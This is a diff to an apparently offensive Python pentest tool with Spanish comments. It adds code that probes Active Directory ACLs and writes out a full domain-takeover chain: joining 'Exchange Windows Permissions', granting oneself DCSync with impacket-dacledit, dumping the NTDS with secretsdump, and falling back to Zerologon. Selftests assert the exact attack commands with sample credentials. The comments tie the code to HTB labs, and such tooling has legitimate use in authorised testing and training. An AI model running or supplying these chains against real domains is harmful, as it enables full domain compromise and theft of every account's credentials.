@@ -161,7 +161,7 @@ from pathlib import Path
 
 # Versión de la herramienta. Fuente única: la usan --version, el banner y el pie
 # del informe HTML. Mantener en sincronía con CHANGELOG.md y el tag de git.
-__version__ = "2.21.2"
+__version__ = "2.21.3"
 
 # ───────────────────────── Colores ─────────────────────────
 if sys.stdout.isatty() and os.name == "posix" and not os.environ.get("NO_COLOR"):
@@ -1501,7 +1501,7 @@ def _cred_use_cmd(np, ip, user, secret, is_hash=False, port=None):
         return f"psql 'host={ip} user={u}" + (f" port={port}" if port and port != 5432 else "") + "'   # \\l lista bases; si eres superuser: COPY ... FROM PROGRAM → RCE"
     if np == "ldap":
         auth = f"-H {hv}" if is_hash else f"-p {sec}"
-        return f"nxc ldap {ip} -u {uq} {auth} --bloodhound -c All   # recoge BloodHound con la credencial para mapear caminos a DA"
+        return f"nxc ldap {ip} -u {uq} {auth} --bloodhound -c All --dns-server {ip}   # recoge BloodHound con la credencial para mapear caminos a DA"
     if np in ("vnc", "telnet", "rlogin"):
         return f"{'vncviewer' if np == 'vnc' else np} {ip}" + (f" {port}" if port else "") + "   # conecta con la credencial confirmada"
     # genérico (protocolo sin forma dedicada): deja claro el par y el servicio
@@ -6540,6 +6540,18 @@ _ACL_ABUSE_REF = [
      "steps": [
          "bloodyAD … add dcsync ME   # te concedes DS-Replication-Get-Changes[-All]",
          "impacket-secretsdump -just-dc DOM/ME:'PASS'@DC   # ahora DCSync",
+     ]},
+    {"edge": "GenericAll sobre un grupo intermedio que tiene WriteDacl sobre el DOMINIO (2 saltos)",
+     "when": "No controlas el dominio directamente, pero controlas un grupo NO de alto valor (p. ej. 'Exchange "
+             "Windows Permissions', visto en HTB Forest) que SÍ tiene WriteDacl sobre el dominio — te unes a "
+             "ese grupo y heredas su WriteDacl para auto-concederte DCSync.",
+     "steps": [
+         "bloodyAD … add groupMember 'GRUPO-INTERMEDIO' ME   # 1) únete usando tu GenericAll/miembros sobre el grupo",
+         "net rpc group addmem 'GRUPO-INTERMEDIO' ME -U DOM/ME%'PASS' -S DC   # alternativa SAMR si LDAP reporta éxito sin persistir (visto en vivo); no vale con hash",
+         "nxc ldap DC -u ME -p 'PASS' --groups 'GRUPO-INTERMEDIO'   # 2) confirma el MEMBER real del grupo (no memberOf del usuario)",
+         "impacket-dacledit -action write -rights DCSync -principal ME -target-dn 'DC=...,DC=...' DOM/ME:'PASS'@DC   # 3) con el WriteDacl heredado: te concedes DCSync (si da INSUFF_ACCESS, vuelve a autenticar tras el paso 1)",
+         "impacket-secretsdump -just-dc DOM/ME:'PASS'@DC   # 4) DCSync confirmado por la ACE de arriba",
+         "# si ERROR_DS_DRA_BAD_DN persiste en varios clientes pese a la ACE escrita: sospecha del lab, no de la técnica — Zerologon como plan B",
      ]},
     {"edge": "ReadGMSAPassword sobre una gMSA",
      "when": "Lees el managed password (msDS-ManagedPassword) de una gMSA → su hash NT directamente (no hay que crackear nada).",
@@ -13242,6 +13254,15 @@ _ACL_HV_GROUPS = ("Domain Admins", "Enterprise Admins", "Administrators")
 # Admins/Enterprise Admins/Administrators (eso necesitaría primero listar cada grupo con
 # --groups y luego auditar cada miembro) — queda como mejora futura documentada.
 _ACL_HV_ACCOUNTS = ("Administrator",)
+# Grupos que, en una instalación AD con Exchange por defecto, tienen WriteDacl/GenericAll SOBRE
+# EL DOMINIO aunque el propio grupo no sea de alto valor (no es Domain Admins) — la ruta real de
+# 2 saltos: controlas el grupo (GenericAll/miembros) → el grupo controla el dominio (WriteDacl) →
+# te concedes DCSync. 'Exchange Windows Permissions' es el caso real más citado (HTB Forest y
+# otros labs con Exchange: el grupo recibe WriteDacl sobre el dominio en la instalación por
+# defecto, y 'Account Operators' puede meter miembros ahí sin ser Domain Admin). MVP: lista
+# curada, no barre todos los grupos del dominio (eso exigiría primero un `nxc ldap --groups`
+# completo y auditar cada uno — mejora futura documentada, igual que _ACL_HV_GROUPS).
+_ACL_WRITEDACL_GROUPS = ("Exchange Windows Permissions",)
 # Derechos de una ACE que dan CONTROL del objeto (o permiten meter miembros en un grupo) → abuso.
 # Nombres EXACTOS como los imprime daclread (ACCESS_MASK/SIMPLE_PERMISSIONS/
 # ALLOWED_OBJECT_ACE_MASK_FLAGS de nxc/modules/daclread.py): 'WriteDACL' (no 'WriteDacl'),
@@ -13316,6 +13337,58 @@ def _acl_abuse_cmds(rights, target, u, secret, is_hash, domain, ip, kind="group"
                 final.replace(f"# {step_tag}", f"# 2) {step_tag}")]
     # GenericAll/FullControl/GenericWrite/WriteProperties/Self → acción directa (1 paso)
     return [final]
+
+
+def _acl_chain_cmds(grp, u, secret, is_hash, domain, ip, base_dn):
+    """Comandos para la técnica de 2 saltos 'WriteDacl heredado → auto-concesión de DCSync':
+    controlas (GenericAll/miembros) un grupo INTERMEDIO que a su vez tiene WriteDacl sobre el
+    DOMINIO → te unes al grupo → usas su WriteDacl para concederte DCSync → vuelcas el NTDS.
+    Visto en vivo (HTB Forest, 'Exchange Windows Permissions'). Encadena, en este orden exacto:
+      1) Unirse al grupo — bloodyAD (fiable contra IP sin FQDN, ver _acl_abuse_cmds); 'net rpc
+         group addmem' se ofrece como alternativa SAMR con un caveat EXPLÍCITO (visto en vivo: la
+         escritura LDAP puede reportar éxito sin persistir el cambio — si pasa, probar net rpc;
+         no soporta pass-the-hash, solo se ofrece sin -H).
+      2) Verificar la membership de verdad por el atributo 'member' DEL GRUPO (nxc --groups), NO
+         por memberOf del usuario (memberOf solo ve membership directa, no sirve para confirmar
+         esto; visto en vivo).
+      3) Nota de saneamiento: tras el salto SAMR/LDAP, dacledit puede dar INSUFF_ACCESS hasta
+         refrescar el ticket/sesión (re-login).
+      4) Escribir la ACE de DCSync con el WriteDacl AHORA heredado del grupo (impacket-dacledit;
+         bloodyAD add dcsync como alternativa si dacledit falla).
+      5) Nota de saneamiento: ntpdate (clock skew) + DC en /etc/hosts antes de secretsdump.
+      6) DCSync.
+      7) Nota de fallback: si ERROR_DS_DRA_BAD_DN persiste en varios clientes PESE a la ACE
+         escrita, es la instancia/lab, no la técnica — probar Zerologon como plan B.
+    Puro → testeable sin red."""
+    uq = shlex.quote(u)
+    gq = shlex.quote(grp)
+    cred_bloody = f"-u {uq} -p " + _sec_disp(secret, is_hash)
+    bloody_base = f"bloodyAD --host {ip} -d {domain} {cred_bloody}"
+    sd_sec = secret if SHOW_SECRETS else "***"
+    nxc_auth = f"-H {sd_sec}" if is_hash else f"-p {sd_sec}"
+    if is_hash:
+        dacledit_auth = f"-hashes :{sd_sec} {domain}/{uq}"
+        secretsdump_auth = f"-hashes :{sd_sec} {domain}/{uq}@{ip}"
+    else:
+        dacledit_auth = f"{domain}/{uq}:{sd_sec}"
+        secretsdump_auth = f"{domain}/{uq}:{sd_sec}@{ip}"
+    cmds = [
+        f"{bloody_base} add groupMember {gq} {uq}   # 1) te unes al grupo intermedio con el GenericAll/miembros que ya tienes"]
+    if not is_hash:
+        cmds.append(
+            f"net rpc group addmem {gq} {uq} -U {domain}/{uq}%{sd_sec} -S {ip}   "
+            "# alternativa SAMR a (1) si la escritura LDAP reporta éxito pero NO persiste (visto en vivo) — necesita FQDN, no solo IP; no vale con -H")
+    cmds += [
+        f"nxc ldap {ip} -u {uq} {nxc_auth} --groups {gq}   # 2) verifica el MEMBER real del grupo (no el memberOf del usuario) — confirma que (1) persistió",
+        "# 3) si dacledit falla con INSUFF_ACCESS justo después de (1): la membership aún no se refrescó en tu ticket/sesión — vuelve a autenticar (re-login/re-kinit) y repite",
+        f"impacket-dacledit -action write -rights DCSync -principal {uq} -target-dn {shlex.quote(base_dn)} {dacledit_auth}   "
+        f"# 4) con el WriteDacl heredado de '{grp}' sobre el dominio: te concedes DCSync (alternativa si falla: 'bloodyAD … add dcsync {u}')",
+        f"sudo ntpdate -u {ip}   # 5a) sincroniza el reloj con el DC ANTES de (6) — Kerberos/DCSync fallan con clock skew",
+        f"echo '{ip} {domain}' | sudo tee -a /etc/hosts   # 5b) DC resoluble por FQDN antes de (6) — algunos clientes de secretsdump lo exigen",
+        f"impacket-secretsdump -just-dc {secretsdump_auth}   # 6) DCSync confirmado por la ACE de (4): vuelca el NTDS entero",
+        "# 7) si ves ERROR_DS_DRA_BAD_DN de forma PERSISTENTE en varios clientes (impacket/nxc/mimikatz) PESE a que la ACE de (4) se escribió bien: sospecha del lab, no de la técnica — prueba Zerologon (CVE-2020-1472) como plan B si el DC es vulnerable",
+    ]
+    return cmds
 
 
 def _surface_acl_abuse(res, nxc, ip, u, secret, is_hash, domain, base_dn, auth_args, shown_auth, seen):
@@ -13401,6 +13474,36 @@ def _surface_acl_abuse(res, nxc, ip, u, secret, is_hash, domain, base_dn, auth_a
                     "(meterse en el grupo) — la ruta que normalmente hay que buscar con BloodHound a mano")
         if rights and _add_once(res, "critica", _grp_txt, f"ACL {grp}", seen):
             _attach_cmd(res, _grp_txt, _acl_abuse_cmds(rights, grp, u, secret, is_hash, domain, ip))
+    # 2c) WriteDacl heredado → auto-concesión de DCSync (técnica de 2 saltos, ver
+    # _acl_chain_cmds): un grupo intermedio NO HV (p. ej. 'Exchange Windows Permissions', ver
+    # _ACL_WRITEDACL_GROUPS) puede tener WriteDacl sobre el dominio aunque no sea Domain Admins.
+    # Si la credencial controla ESE grupo (mismo check que arriba) Y el grupo a su vez tiene
+    # WriteDacl/GenericAll/WriteOwner sobre el dominio raíz (daclread con PRINCIPAL=<grupo>,
+    # igual mecanismo de solo lectura que el check 1b pero filtrando por el grupo en vez de por
+    # la credencial), es una ruta real a DCSync que el check de arriba (solo grupos HV) no ve.
+    # Si ya hay DCSync viable por otra vía, no hace falta la cadena — se omite para no duplicar.
+    if not dcsync_viable:
+        for grp in _ACL_WRITEDACL_GROUPS:
+            rc, out = _dacl([f"TARGET={grp}", f"PRINCIPAL={u}", "ACTION=read"])
+            rights = _parse_daclread_rights(out)
+            _step(res, f"{nxc} ldap {ip} {shown_auth} -M daclread -o TARGET={shlex.quote(grp)} PRINCIPAL={u}",
+                  bool(rights), _m(out),
+                  note=f"¿esta credencial tiene control abusable sobre el grupo intermedio '{grp}'? (no es Domain Admins, "
+                       "pero puede tener WriteDacl sobre el dominio — ver el siguiente check)")
+            if not rights:
+                continue
+            rc_g, out_g = _dacl([f"TARGET_DN={base_dn}", f"PRINCIPAL={grp}", "ACTION=read"])
+            grp_dom_rights = _parse_daclread_rights(out_g)
+            _step(res, f"{nxc} ldap {ip} {shown_auth} -M daclread -o TARGET_DN={base_dn} PRINCIPAL={shlex.quote(grp)}",
+                  bool(grp_dom_rights), _m(out_g),
+                  note=f"¿'{grp}' tiene a su vez control abusable (WriteDACL/GenericAll/WriteOwner) sobre el dominio raíz? → "
+                       f"si sí, unirte a '{grp}' te da esa ruta a DCSync en 2 saltos")
+            if any(r in grp_dom_rights for r in ("GenericAll", "FullControl", "WriteDACL", "WriteOwner")):
+                _chain_txt = (f"AD (cred {u}): «{u}» tiene {', '.join(rights)} sobre el grupo '{grp}', y '{grp}' tiene "
+                              f"{', '.join(grp_dom_rights)} sobre el dominio → ruta de 2 saltos a DCSync (únete al grupo, "
+                              "usa su WriteDacl para concederte DCSync)")
+                if _add_once(res, "critica", _chain_txt, f"ACL cadena {grp}", seen):
+                    _attach_cmd(res, _chain_txt, _acl_chain_cmds(grp, u, secret, is_hash, domain, ip, base_dn))
     # 3) Control abusable sobre CUENTAS de alto valor (no solo grupos): con control sobre la
     # propia cuenta 'Administrator' no hace falta meterte en ningún grupo, le reseteas la
     # contraseña y entras directamente como ella. Pasada adicional con RIGHTS=ResetPassword
@@ -18797,6 +18900,81 @@ def selftest():
     assert "gMSA/cuenta de equipo o exige smart card" in _acl_sh_next, _acl_sh_next
     assert not any("certipy shadow auto" in n for n in _acl_res["next"]), _acl_res["next"]   # WriteDACL-only: no aplica
 
+    # P2 (operator-asked, visto en vivo HTB Forest): técnica de 2 saltos "WriteDacl heredado →
+    # auto-concesión de DCSync" — controlas un grupo NO de alto valor ('Exchange Windows
+    # Permissions', ver _ACL_WRITEDACL_GROUPS) y ESE grupo tiene WriteDacl sobre el dominio →
+    # cadena completa de comandos (unirte al grupo, verificar member, dacledit write DCSync,
+    # secretsdump). El check de grupos HV (arriba) NO ve esta ruta: el grupo intermedio no es
+    # Domain Admins/Enterprise Admins/Administrators.
+    _real_rcr_acl6 = _run_capture_retry
+
+    def _fake_daclread_chain(cmd, timeout=None, quiet=False, **kw):
+        s = " ".join(cmd)
+        if "TARGET=Exchange Windows Permissions" in cmd and "PRINCIPAL=CT059" in cmd:
+            return 0, ("LDAP x 389 DC ACE[0] info\nLDAP x 389 DC \tAccess mask               : GenericAll (0x10000000)\n"
+                       "LDAP x 389 DC \tTrustee (SID)             : DOM\\CT059 (S-1-5-21-1-2-3-1130)")
+        if "TARGET_DN=dc=inlanefreight,dc=local" in s and "PRINCIPAL=Exchange Windows Permissions" in cmd:
+            return 0, ("LDAP x 389 DC ACE[1] info\nLDAP x 389 DC \tAccess mask               : WriteDACL (0x40000)\n"
+                       "LDAP x 389 DC \tTrustee (SID)             : DOM\\Exchange Windows Permissions (S-1-5-21-1-2-3-1125)")
+        return 0, "LDAP x 389 DC [*] sin ACE para este principal"
+    globals()["_run_capture_retry"] = _fake_daclread_chain
+    _acl_chain = _fp("reuse-ldap", "x", [389])
+    try:
+        _surface_acl_abuse(_acl_chain, "FAKE_NXC", "172.16.7.3", "CT059", "charlie1", False,
+                           "inlanefreight.local", "dc=inlanefreight,dc=local",
+                           ["-u", "CT059", "-p", "/tmp/x.pw"], "-u CT059 -p '***'", set())
+    finally:
+        globals()["_run_capture_retry"] = _real_rcr_acl6
+    _chain_crit = [t for s, t in _acl_chain["findings"] if s == "critica"]
+    assert any("Exchange Windows Permissions" in t and "ruta de 2 saltos a DCSync" in t for t in _chain_crit), _chain_crit
+    _chain_next = " ".join(_acl_chain["next"])
+    assert "bloodyAD --host 172.16.7.3 -d inlanefreight.local -u CT059 -p charlie1 add groupMember 'Exchange Windows Permissions' CT059" in _chain_next, _chain_next
+    assert "net rpc group addmem 'Exchange Windows Permissions' CT059 -U inlanefreight.local/CT059%charlie1 -S 172.16.7.3" in _chain_next, _chain_next
+    assert "nxc ldap 172.16.7.3 -u CT059 -p charlie1 --groups 'Exchange Windows Permissions'" in _chain_next, _chain_next
+    assert "impacket-dacledit -action write -rights DCSync -principal CT059 -target-dn dc=inlanefreight,dc=local inlanefreight.local/CT059:charlie1" in _chain_next, _chain_next
+    assert "impacket-secretsdump -just-dc inlanefreight.local/CT059:charlie1@172.16.7.3" in _chain_next, _chain_next
+    assert "ERROR_DS_DRA_BAD_DN" in _chain_next and "Zerologon" in _chain_next
+    assert "INSUFF_ACCESS" in _chain_next and "ntpdate" in _chain_next and "/etc/hosts" in _chain_next
+
+    # Pass-the-hash en la cadena: 'net rpc' (solo soporta contraseña en claro) NO debe ofrecerse
+    # con -H; dacledit/secretsdump SÍ en formato hash ('-hashes :HASH').
+    _real_rcr_acl6h = _run_capture_retry
+    globals()["_run_capture_retry"] = _fake_daclread_chain
+    _acl_chain_h = _fp("reuse-ldap", "x", [389])
+    try:
+        _surface_acl_abuse(_acl_chain_h, "FAKE_NXC", "172.16.7.3", "CT059", "aad3...:abcd1234", True,
+                           "inlanefreight.local", "dc=inlanefreight,dc=local",
+                           ["-u", "CT059", "-H", "aad3...:abcd1234"], "-u CT059 -H '***'", set())
+    finally:
+        globals()["_run_capture_retry"] = _real_rcr_acl6h
+    _chain_h_next = " ".join(_acl_chain_h["next"])
+    assert "net rpc group addmem" not in _chain_h_next, _chain_h_next   # no vale con hash
+    assert "-hashes :aad3...:abcd1234 inlanefreight.local/CT059" in _chain_h_next, _chain_h_next
+    assert "CT059@172.16.7.3" in _chain_h_next, _chain_h_next   # secretsdump en forma hash
+
+    # Si ya hay DCSync viable por otra vía (derecho directo sobre el dominio), la cadena de 2
+    # saltos NO debe repetirse — sería un hallazgo redundante para el mismo objetivo final.
+    def _fake_daclread_dcsync_direct(cmd, timeout=None, quiet=False, **kw):
+        s = " ".join(cmd)
+        if "RIGHTS=DCSync" in s:
+            return 0, ("LDAP x 389 DC ACE[0] info\nLDAP x 389 DC \tAccess mask               : ControlAccess\n"
+                       "LDAP x 389 DC \tObject type (GUID)        : DS-Replication-Get-Changes-All (1131f6ad-9c07-11d1-f79f-00c04fc2dcd2)\n"
+                       "LDAP x 389 DC \tTrustee (SID)             : DOM\\CT059 (S-1-5-21-1-2-3-1130)")
+        if "TARGET=Exchange Windows Permissions" in cmd and "PRINCIPAL=CT059" in cmd:
+            return 0, ("LDAP x 389 DC ACE[0] info\nLDAP x 389 DC \tAccess mask               : GenericAll (0x10000000)\n"
+                       "LDAP x 389 DC \tTrustee (SID)             : DOM\\CT059 (S-1-5-21-1-2-3-1130)")
+        return 0, "LDAP x 389 DC [*] sin ACE para este principal"
+    _real_rcr_acl6d = _run_capture_retry
+    globals()["_run_capture_retry"] = _fake_daclread_dcsync_direct
+    _acl_chain_skip = _fp("reuse-ldap", "x", [389])
+    try:
+        _surface_acl_abuse(_acl_chain_skip, "FAKE_NXC", "172.16.7.3", "CT059", "charlie1", False,
+                           "inlanefreight.local", "dc=inlanefreight,dc=local",
+                           ["-u", "CT059", "-p", "/tmp/x.pw"], "-u CT059 -p '***'", set())
+    finally:
+        globals()["_run_capture_retry"] = _real_rcr_acl6d
+    assert not any("ruta de 2 saltos a DCSync" in t for s, t in _acl_chain_skip["findings"]), _acl_chain_skip["findings"]
+
     # BUG: GenericAll sobre el DOMINIO raíz (sin ACE con GUID DCSync) también implica DCSync — la
     # primera pasada con RIGHTS=DCSync no lo detecta (filtra por GUID), la 2a sin filtro sí. Caso real.
     _real_rcr_acl3 = _run_capture_retry
@@ -21195,6 +21373,12 @@ def selftest():
     assert _cred_use_cmd("ftp", "10.0.0.1", "u", "p").startswith("ftp 10.0.0.1")
     assert _cred_use_cmd("vnc", "10.0.0.1", "", "p", port=5900).startswith("vncviewer 10.0.0.1 5900")
     assert _cred_use_cmd("imap", "10.0.0.1", "u", "p").startswith("nxc imap 10.0.0.1 -u u -p p")  # genérico
+    # P2 (operator-asked, visto en vivo HTB Sauna/EGOTISTICAL-BANK.LOCAL): sin --dns-server, nxc
+    # falla con "Could not find a domain controller" — el Paso 0 de BloodHound vía _cred_use_cmd
+    # (reuse-cred/spray/db-cred/provided-cred) debe llevarlo siempre, igual que el otro codepath
+    # de recolección (_creds_enum) que ya lo tenía.
+    assert "--dns-server 10.0.0.1" in _cred_use_cmd("ldap", "10.0.0.1", "u", "p")
+    assert "--dns-server 10.0.0.1" in _cred_use_cmd("ldap", "10.0.0.1", "u", "aabbcc", is_hash=True)
     globals()["SHOW_SECRETS"] = False
     try:
         assert "-p '***'" in _cred_use_cmd("winrm", "10.0.0.1", "u", "s")          # máscara en -p
